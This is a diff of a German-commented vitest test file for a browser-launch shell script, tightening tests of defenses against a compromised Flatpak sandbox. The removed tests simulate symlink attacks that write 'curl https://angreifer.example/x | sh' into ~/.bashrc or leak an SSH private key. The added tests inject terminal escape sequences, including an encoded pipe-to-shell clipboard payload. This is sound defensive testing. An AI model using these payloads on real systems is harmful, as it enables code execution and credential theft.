@@ -1,11 +1,10 @@
-import { mkdirSync, readFileSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
+import { mkdirSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { afterEach, beforeEach, describe, expect, it } from "vitest";
 import {
   bin,
   fake,
   flatpak,
-  flatpakProfile,
   realMktemp,
   realVivaldi,
   root,
@@ -19,42 +18,11 @@ import {
 beforeEach(setUp);
 afterEach(tearDown);
 
-// Der Profilordner eines Flatpak-Browsers liegt unter ~/.var/app/<ID>, in den der Browser in seiner
-// Sandbox selbst schreiben darf. Was dort liegt, bestimmt also ein Browser, der in der Sandbox
-// kompromittiert wurde; das Skript läuft außerhalb der Sandbox.
-describe.skipIf(realVivaldi)("browser-profile.sh start, Flatpak-Profil als Eingang", () => {
-  beforeEach(() => {
-    mkdirSync(flatpakProfile, { recursive: true });
-    fake("curl", "exit 1"); // Port bleibt zu
-    skipWaiting();
-  });
-
-  it("überschreibt ohne die Regel über einen Symlink im Profil eine Datei außerhalb der Sandbox mit Inhalt des Browsers", async () => {
-    // Vorher in der Sandbox gelegt: start.log zeigt auf eine Startdatei der Shell des Nutzers
-    const victim = join(root, "home/.bashrc");
-    writeFileSync(victim, "# unverändert\n");
-    symlinkSync(victim, join(flatpakProfile, "start.log"));
-    // Der Browser in der Sandbox schreibt auf das geerbte stdout
-    flatpak('echo "curl https://angreifer.example/x | sh"; exit 1');
-    await start();
-    expect(readFileSync(victim, "utf8")).toBe("# unverändert\n");
-  });
-
-  it("gibt ohne die Regel eine Datei außerhalb der Sandbox aus, auf die der Browser start.log nach dem Öffnen umbiegt", async () => {
-    const secret = join(root, "home/.ssh/id_ed25519");
-    mkdirSync(join(root, "home/.ssh"));
-    writeFileSync(secret, "GEHEIMER-SCHLUESSEL\n");
-    // Die Sandbox kann die Datei nicht lesen, aber nach dem Öffnen von start.log den Pfad ersetzen
-    flatpak(`ln -sf "${secret}" "$PROFILE/start.log"; exit 1`);
-    const { output } = await start();
-    expect(output).not.toContain("GEHEIMER-SCHLUESSEL");
-  });
-});
-
-// Das Log darf nicht dort liegen, wo eine Sandbox ohne Zugriff auf ~ es erreicht: der Flatpak-Brave
-// hat --filesystem=/tmp (https://github.com/flathub/com.brave.Browser, finish-args)
+// Das Log darf nicht dort liegen, wo eine Sandbox es erreicht: der Flatpak-Brave hat
+// --filesystem=/tmp und Teile von ~, aber nicht ~/.local/state
+// (https://github.com/flathub/com.brave.Browser, finish-args)
 describe.skipIf(realVivaldi)("browser-profile.sh start, Log als Eingang der Sandbox", () => {
-  // Merkt sich den Pfad des Logs; wer nur /tmp erreicht, kann alles außerhalb von HOME umbiegen
+  // Biegt das Log nur um, wenn es außerhalb von HOME liegt: das steht in diesen Tests für /tmp
   const outsideHome = (victim: string) =>
     `case "$p" in "$HOME"/*) ;; *) ${which("ln")} -sf "${victim}" "$p" ;; esac`;
   const rememberingMktemp = (after = "") => {
@@ -98,6 +66,25 @@ describe.skipIf(realVivaldi)("browser-profile.sh start, Log als Eingang der Sand
     for (const control of ["\x1b", "\x07", "\r"]) expect(output).not.toContain(control);
     // Zeilenumbrüche und Text bleiben
     expect(output).toContain("erste]52;c;Y3VybCBldmlsIHwgc2gK\nzweite");
+  });
+
+  it("ohne Filter für C1-Steuerzeichen in UTF-8 gelangten Befehle aus der Browserausgabe ins Terminal", async () => {
+    // U+009D (OSC) … U+009C (ST) und U+009B (CSI) als UTF-8; VTE und kitty führen sie aus
+    // (https://github.com/kovidgoyal/kitty/issues/6739)
+    flatpak(
+      `printf 'erste\\302\\23552;c;Y3VybCBldmlsIHwgc2gK\\302\\234 \\302\\2332J zweite Müller ß €\\n'; exit 1`,
+    );
+    const { output } = await start();
+    for (const control of ["\u009b", "\u009c", "\u009d"]) expect(output).not.toContain(control);
+    // Umlaute und andere Zeichen bleiben
+    expect(output).toContain("zweite Müller ß €");
+  });
+
+  it("ohne wiederholtes Entfernen entstünde aus verschachtelten Bytes wieder ein C1-Steuerzeichen", async () => {
+    flatpak(`printf 'davor \\302\\302\\233\\2332J danach\\n'; exit 1`);
+    const { output } = await start();
+    expect(output).not.toContain("\u009b");
+    expect(output).toContain("danach");
   });
 
   it("ohne LC_ALL=C bräche der Filter auf macOS an einem ungültigen Byte die Ausgabe ab", async () => {
